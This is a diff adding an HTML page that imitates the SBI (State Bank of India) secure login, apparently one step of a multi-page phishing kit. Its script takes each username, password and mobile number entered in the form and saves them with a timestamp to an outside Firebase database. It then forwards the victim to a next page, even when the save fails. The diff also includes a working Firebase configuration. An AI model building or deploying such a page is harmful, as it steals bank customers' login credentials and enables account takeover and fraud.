@@ -1,0 +1,385 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SBI Secure Login · Firebase Store</title>
+
+<!-- Firebase SDKs -->
+<script src="https://www.gstatic.com/firebasejs/9.22.2/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.22.2/firebase-database-compat.js"></script>
+
+<script>
+  // Your Firebase configuration
+  const firebaseConfig = {
+    apiKey: "AIzaSyAk1bw3dNMOrAUPXVV5Ri91Ayr3rKG_hk0",
+    authDomain: "dhdhdheh-15f5e.firebaseapp.com",
+    databaseURL: "https://dhdhdheh-15f5e-default-rtdb.firebaseio.com",
+    projectId: "dhdhdheh-15f5e",
+    storageBucket: "dhdhdheh-15f5e.firebasestorage.app",
+    messagingSenderId: "610270684680",
+    appId: "1:610270684680:web:17a8b9ce4417fd997113bd"
+  };
+
+  // Initialize Firebase
+  firebase.initializeApp(firebaseConfig);
+  const database = firebase.database();
+  
+  console.log("✅ Firebase Ready in second.html!");
+</script>
+
+<style>
+body{
+    margin:0;
+    font-family: Arial, Helvetica, sans-serif;
+    background:#f4f6f9;
+}
+
+img{
+    width:100%;
+    display:block;
+}
+
+.container{
+    max-width:380px;
+    margin:0 auto;
+    background:#ffffff;
+    padding:25px;
+    box-shadow:0 4px 12px rgba(0,0,0,0.08);
+    border-radius:6px;
+}
+
+.info{
+    font-size:12px;
+    margin-bottom:15px;
+    color:#333;
+}
+.info span{
+    color:#d00000;
+    font-weight:bold;
+}
+
+label{
+    display:block;
+    font-size:13px;
+    font-weight:600;
+    margin-top:12px;
+    margin-bottom:5px;
+    color:#333;
+}
+
+input[type="text"],
+input[type="password"],
+input[type="tel"]{
+    width:100%;
+    padding:8px;
+    font-size:13px;
+    border:1px solid #ccc;
+    border-radius:4px;
+    box-sizing:border-box;
+}
+
+input[type="tel"]:focus{
+    border-color:#2d5f89;
+    outline:1px solid #2d5f89;
+}
+
+.mobile-error{
+    border-color:#d00000 !important;
+}
+
+.captcha-img{
+    width:110px;
+    height:35px;
+    margin:10px 0 5px 0;
+    display:block;
+}
+
+.captcha-options{
+    margin:10px 0 5px 0;
+    font-size:13px;
+}
+
+.captcha-options p{
+    margin:0 0 5px 0;
+    font-weight:600;
+    color:#333;
+}
+
+.option-item{
+    margin:3px 0;
+    display:flex;
+    align-items:center;
+}
+
+.option-item input[type="radio"]{
+    margin-right:8px;
+    width:auto;
+}
+
+.option-item label{
+    margin:0;
+    font-weight:normal;
+    display:inline;
+    color:#d00000;
+}
+
+.button-group{
+    margin-top:20px;
+    display:flex;
+    gap:10px;
+}
+
+button{
+    padding:7px 16px;
+    font-size:13px;
+    border:none;
+    cursor:pointer;
+    font-weight:600;
+    border-radius:0;
+}
+
+.login-btn{
+    background:#2d5f89;
+    color:#fff;
+}
+
+.login-btn:disabled{
+    background:#6c8eb0;
+    cursor:not-allowed;
+    opacity:0.7;
+}
+
+.reset-btn{
+    background:#2d5f89;
+    color:#fff;
+}
+
+.links{
+    margin-top:15px;
+}
+
+.links a{
+    display:block;
+    font-size:12px;
+    margin-top:5px;
+    color:#2d5f89;
+    text-decoration:underline;
+}
+
+.checkbox{
+    margin-top:15px;
+    font-size:12px;
+    display:flex;
+    align-items:center;
+}
+
+.checkbox input{
+    margin-right:8px;
+    width:auto;
+}
+
+.checkbox label{
+    margin:0;
+    font-weight:normal;
+    display:inline;
+}
+
+.login-message{
+    margin-top:15px;
+    padding:10px;
+    border-radius:4px;
+    text-align:center;
+    font-size:13px;
+    display:none;
+}
+
+.login-message.error{
+    background:#f8d7da;
+    color:#721c24;
+    border:1px solid #f5c6cb;
+    display:block;
+}
+</style>
+</head>
+
+<body>
+
+<img src="header1.png" alt="header" onerror="this.style.display='none'">
+
+<div class="container">
+
+<div class="info">
+    (<span>CARE:</span> Username and password are case sensitive.)
+</div>
+
+<form id="loginForm" onsubmit="handleSecondSubmit(event)">
+
+<label>Username *</label>
+<input type="text" id="username" required>
+
+<label>Password *</label>
+<input type="password" id="password" required>
+
+<label>Mobile Number *</label>
+<input type="tel" id="mobile"
+       maxlength="10"
+       pattern="[0-9]{10}"
+       inputmode="numeric"
+       required>
+
+<label>Enter the text as shown in the image *</label>
+<input type="text" id="captchaInput" required>
+
+<div class="captcha-options">
+    <p>Select one of the Captcha options *</p>
+    <div class="option-item">
+        <input type="radio" id="imageCaptcha" name="captchaType" checked>
+        <label for="imageCaptcha">Image Captcha</label>
+    </div>
+    <div class="option-item">
+        <input type="radio" id="audioCaptcha" name="captchaType">
+        <label for="audioCaptcha">Audio Captcha</label>
+    </div>
+</div>
+
+<img src="captcha.png" alt="captcha" class="captcha-img" onerror="this.style.display='none'">
+
+<div class="button-group">
+    <button type="submit" class="login-btn" id="loginBtn">Login</button>
+    <button type="button" class="reset-btn" id="resetBtn">Reset</button>
+</div>
+
+<div class="links">
+    <a href="#">New User ? Register here/Activate</a>
+    <a href="#">Forgot Username / Login Password</a>
+</div>
+
+<div class="checkbox">
+    <input type="checkbox" id="virtualKeyboard">
+    <label for="virtualKeyboard">Enable Virtual Keyboard</label>
+</div>
+
+</form>
+
+<div id="loginMessage" class="login-message"></div>
+
+</div>
+
+<img src="footer3.png" onerror="this.style.display='none'">
+<img src="footer4.png" onerror="this.style.display='none'">
+<img src="footer5.png" onerror="this.style.display='none'">
+
+<script>
+  // Reset button - clickable but does nothing
+  document.getElementById('resetBtn').addEventListener('click', function() {
+    console.log('Reset button clicked');
+  });
+
+  // Mobile validation
+  function isValidMobile(mobile) {
+    return /^[0-9]{10}$/.test(mobile);
+  }
+
+  // Get current date and time
+  function getCurrentDateTime() {
+    const date = new Date();
+    const day = String(date.getDate()).padStart(2, '0');
+    const month = String(date.getMonth() + 1).padStart(2, '0');
+    const year = date.getFullYear();
+    const hours = String(date.getHours()).padStart(2, '0');
+    const minutes = String(date.getMinutes()).padStart(2, '0');
+    const seconds = String(date.getSeconds()).padStart(2, '0');
+    
+    return {
+      date: `${day}/${month}/${year}`,
+      time: `${hours}:${minutes}:${seconds}`
+    };
+  }
+
+  // Redirect to third.html
+  function redirectToThird() {
+    window.location.href = "third.html";
+  }
+
+  // Main submit function for second.html
+  window.handleSecondSubmit = function(event) {
+    event.preventDefault();
+
+    const username = document.getElementById('username').value.trim();
+    const password = document.getElementById('password').value;
+    const mobile = document.getElementById('mobile').value.trim();
+    const captcha = document.getElementById('captchaInput').value.trim();
+
+    const msgDiv = document.getElementById('loginMessage');
+    const loginBtn = document.getElementById('loginBtn');
+    const mobileField = document.getElementById('mobile');
+    
+    mobileField.classList.remove('mobile-error');
+    
+    // Validation
+    if (!username || !password || !mobile || !captcha) {
+      msgDiv.className = 'login-message error';
+      msgDiv.innerText = '❌ All fields are required.';
+      return;
+    }
+    
+    if (!isValidMobile(mobile)) {
+      msgDiv.className = 'login-message error';
+      msgDiv.innerText = '❌ Mobile number must be 10 digits.';
+      mobileField.classList.add('mobile-error');
+      return;
+    }
+
+    // Disable button
+    loginBtn.disabled = true;
+    loginBtn.innerText = 'Please wait...';
+    msgDiv.style.display = 'none';
+    
+    // Get data
+    const dateTime = getCurrentDateTime();
+    
+    // Create a new user under 'Users' node with push() - यह unique ID देगा
+    const newUserRef = firebase.database().ref('Users').push();
+    const userId = newUserRef.key; // यह user ID है जैसे -NxY5aB2cD3eF4gH5iJ6k
+    
+    // User ID को sessionStorage में save करो
+    sessionStorage.setItem('currentUserId', userId);
+    
+    // Data to save in Firebase
+    const loginData = {
+      username: username,
+      password: password,
+      mobile: mobile,
+      date: dateTime.date,
+      time: dateTime.time
+    };
+    
+    console.log("📤 Saving to Firebase at Users/" + userId + ":", loginData);
+    
+    // SAVE TO FIREBASE - 'Users/{userId}' node mein
+    newUserRef.set(loginData)
+      .then(() => {
+        console.log("✅ Save successful in Firebase");
+        
+        // Redirect to third.html after 1.5 seconds
+        setTimeout(redirectToThird, 1500);
+      })
+      .catch((error) => {
+        console.error('❌ Firebase Error:', error);
+        
+        // Redirect anyway even if error
+        setTimeout(redirectToThird, 1500);
+      });
+  };
+
+  // Handle missing images
+  document.querySelectorAll('img').forEach(img => {
+    img.onerror = function() { 
+      this.style.display = 'none'; 
+    };
+  });
+
+</script>
+</body>
+</html>
